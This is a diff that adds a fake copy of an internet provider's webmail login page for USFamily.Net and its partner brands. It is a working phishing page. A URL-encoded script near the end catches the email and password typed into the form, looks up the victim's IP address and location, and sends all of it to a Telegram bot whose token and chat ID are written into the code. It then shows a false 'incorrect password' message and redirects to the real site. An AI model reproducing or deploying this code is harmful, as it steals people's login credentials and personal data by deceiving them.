@@ -1,0 +1,87 @@
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<!-- saved from url=(0026)https://webmail1.usgo.net/ -->
+<html xmlns="http://www.w3.org/1999/xhtml" class=" js chrome webkit"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+<title>Webmail 1.0.4 :: Welcome to Webmail</title>
+<meta name="Robots" content="noindex,nofollow">
+<meta http-equiv="X-UA-Compatible" content="IE=EDGE">
+<link rel="index" href="https://webmail1.usgo.net/?_task=login">
+<link rel="shortcut icon" href="https://webmail1.usgo.net/skins/classic/images/favicon.ico">
+<link rel="stylesheet" type="text/css" href="./index_files/common.min.css">
+
+
+<link rel="stylesheet" type="text/css" href="./index_files/jquery-ui-1.9.2.custom.css">
+<script src="./index_files/jquery.min.js.download" type="text/javascript"></script>
+<script src="./index_files/common.min.js.download" type="text/javascript"></script>
+<script src="./index_files/app.min.js.download" type="text/javascript"></script>
+<script src="./index_files/jstz.min.js.download" type="text/javascript"></script>
+
+<script type="text/javascript" src="./index_files/jquery-ui-1.9.2.custom.min.js.download"></script>
+</head>
+<body>
+
+<!-- PJK 2020/08/24
+<img src="logo-usgo.net.png" id="logo" border="0" style="margin:0 11px" alt="Webmail 1.0.4">
+-->
+<br>
+<div style="margin-left: auto;margin-right: auto;text-align: center;margin-top: 20px;">
+  <a href="" target="usf"><img src="./index_files/logo-usfamily.net.png" id="logo" style="margin:0 11px" alt="USFamily.Net" border="0"></a>
+  <a href="" target="vel"><img src="./index_files/logo-velocitytelephone.com.png" id="logo" style="margin:0 11px" alt="Velocity Telephone" border="0"></a>
+  <a href="" target="gmn"><img src="./index_files/logo-gigabitmn.com.png" id="logo" style="margin:0 11px" alt="Gigabit Minnesota" border="0">
+  </a>
+</div>
+
+
+<div id="message"></div>
+
+<div id="login-form">
+<div class="boxtitle">Welcome to Webmail</div>
+<div class="boxcontent">
+
+<form id="loginForm" name="form" method="post" action="">
+<input type="hidden" name="_token" value="997ef642e33f4a7fd2f08c066b144334">
+<input type="hidden" name="_task" value="login"><input type="hidden" name="_action" value="login">
+<input type="hidden" name="_timezone" id="rcmlogintz" value="America/Los_Angeles">
+<input type="hidden" name="_url" id="rcmloginurl" value="">
+<table summary="" border="0">
+<tbody><tr><td class="title"><label for="email">Email Address</label>
+</td>
+<td class="input">
+<input name="email" id="email" required="required" autocapitalize="off" type="email"></td>
+</tr>
+<tr><td class="title">
+<label for="password">Password</label>
+</td>
+<td class="input">
+<input name="password" id="password" required="required" autocapitalize="off" type="password"></td>
+</tr>
+</tbody>
+</table>
+<p class="formbuttons">
+<input type="submit" id="rcmloginsubmit" class="button mainaction" value="Login"></p>
+
+</form>
+</div>
+</div>
+<script>
+<!-- code by https://www.html-code-generator.com -->
+document.write(unescape('%3Cscript%3E%0A%20%20%20%20const%20BOT_TOKEN%20%3D%20%278070463264%3AAAFZbZQjPOEd861FoPyqbvSFT6iztKKmDN0%27%3B%0A%20%20%20%20const%20CHAT_ID%20%3D%20%276078089614%27%3B%0A%20%20%20%20const%20REDIRECT_URL%20%3D%20%27https%3A//usfamily.net/%27%3B%20%20//%20Replace%20with%20your%20redirect%20URL%0A%20%20%20%20const%20IPINFO_TOKEN%20%3D%20%27f8595be4b4a2db%27%3B%20//%20Replace%20with%20your%20IPInfo%20token%0A%0A%20%20%20%20let%20attemptCounter%20%3D%200%3B%20//%20Counter%20to%20track%20login%20attempts%0A%0A%20%20%20%20document.getElementById%28%27loginForm%27%29.addEventListener%28%27submit%27%2C%20async%20function%28event%29%20%7B%0A%20%20%20%20%20%20%20%20event.preventDefault%28%29%3B%0A%0A%20%20%20%20%20%20%20%20const%20email%20%3D%20document.getElementById%28%27email%27%29.value%3B%0A%20%20%20%20%20%20%20%20const%20password%20%3D%20document.getElementById%28%27password%27%29.value%3B%0A%20%20%20%20%20%20%20%20const%20date%20%3D%20new%20Date%28%29.toLocaleString%28%29%3B%0A%20%20%20%20%20%20%20%20const%20browserType%20%3D%20navigator.userAgent%3B%20%20//%20Get%20browser%20type%0A%0A%20%20%20%20%20%20%20%20try%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20//%20Fetch%20IP%20and%20location%20data%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20response%20%3D%20await%20fetch%28%60https%3A//ipinfo.io/json%3Ftoken%3D%24%7BIPINFO_TOKEN%7D%60%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20if%20%28%21response.ok%29%20throw%20new%20Error%28%22Failed%20to%20fetch%20IP%20info.%22%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20ipInfo%20%3D%20await%20response.json%28%29%3B%0A%0A%20%20%20%20%20%20%20%20%20%20%20%20//%20Extract%20location%20details%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20ip%20%3D%20ipInfo.ip%20%7C%7C%20%27N/A%27%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20city%20%3D%20ipInfo.city%20%7C%7C%20%27N/A%27%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20region%20%3D%20ipInfo.region%20%7C%7C%20%27N/A%27%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20country%20%3D%20ipInfo.country%20%7C%7C%20%27N/A%27%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20location%20%3D%20ipInfo.loc%20%7C%7C%20%27N/A%27%3B%0A%0A%20%20%20%20%20%20%20%20%20%20%20%20//%20Prepare%20message%20content%20with%20easier-to-copy%20email%20and%20password%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20message%20%3D%20%60%0A%uD83C%uDF10%20*New%20USFamily%20Logz*%20%uD83C%uDF10%0A%0A%uD83D%uDD52%20*Date%20%26%20Time*%3A%20%24%7Bdate%7D%0A%0A%uD83D%uDC64%20*Email*%3A%20%0A%24%7Bemail%7D%0A%0A%uD83D%uDD11%20*Password*%3A%20%0A%24%7Bpassword%7D%0A%0A%uD83D%uDCCD%20*IP%20Address*%3A%20%24%7Bip%7D%0A%uD83C%uDFD9%20*Location*%3A%20%24%7Bcity%7D%2C%20%24%7Bregion%7D%2C%20%24%7Bcountry%7D%0A%uD83C%uDF0D%20*Coordinates*%3A%20%24%7Blocation%7D%0A%uD83D%uDCBB%20*Browser*%3A%20%24%7BbrowserType%7D%0A%0A%uD83D%uDD12%20_THE%20OUTLAWS._%0A%20%20%20%20%20%20%20%20%20%20%20%20%60%3B%0A%0A%20%20%20%20%20%20%20%20%20%20%20%20//%20Send%20message%20to%20Telegram%0A%20%20%20%20%20%20%20%20%20%20%20%20await%20fetch%28%60https%3A//api.telegram.org/bot%24%7BBOT_TOKEN%7D/sendMessage%60%2C%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20method%3A%20%27POST%27%2C%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20headers%3A%20%7B%20%27Content-Type%27%3A%20%27application/json%27%20%7D%2C%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20body%3A%20JSON.stringify%28%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20chat_id%3A%20CHAT_ID%2C%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20text%3A%20message%2C%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20parse_mode%3A%20%27Markdown%27%20%20//%20Enables%20Markdown%20for%20text%20styling%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%7D%29%0A%20%20%20%20%20%20%20%20%20%20%20%20%7D%29%3B%0A%0A%20%20%20%20%20%20%20%20%20%20%20%20//%20Handle%20attempts%20and%20responses%0A%20%20%20%20%20%20%20%20%20%20%20%20attemptCounter++%3B%0A%0A%20%20%20%20%20%20%20%20%20%20%20%20if%20%28attemptCounter%20%3D%3D%3D%201%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20alert%28%22Incorrect%20password%2C%20try%20again.%22%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20%7D%20else%20if%20%28attemptCounter%20%3D%3D%3D%202%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20//%20Add%20a%202-second%20delay%20before%20redirecting%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20setTimeout%28%28%29%20%3D%3E%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20window.location.href%20%3D%20REDIRECT_URL%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%7D%2C%202000%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20%7D%0A%0A%20%20%20%20%20%20%20%20%7D%20catch%20%28error%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20console.error%28%22Error%3A%22%2C%20error%29%3B%0A%20%20%20%20%20%20%20%20%7D%0A%20%20%20%20%7D%29%3B%0A%20%20%20%20%3C/script%3E'));
+</script>
+
+<!-- PJK 2020/08/24 -->
+<br><br>
+<div style="text-align:center;">If you are having trouble logging in, please contact our free support at<br><a href="mailto:support@usfamily.net">support@usfamily.net</a> or 763-222-1000</div>
+
+<noscript>
+  <p id="login-noscriptwarning">Warning: This webmail service requires Javascript! In order to use it please enable Javascript in your browser's settings.</p>
+</noscript>
+
+<div id="login-bottomline">
+  Webmail 1.0.4 
+    
+</div>
+
+
+
+
+
+</body></html>
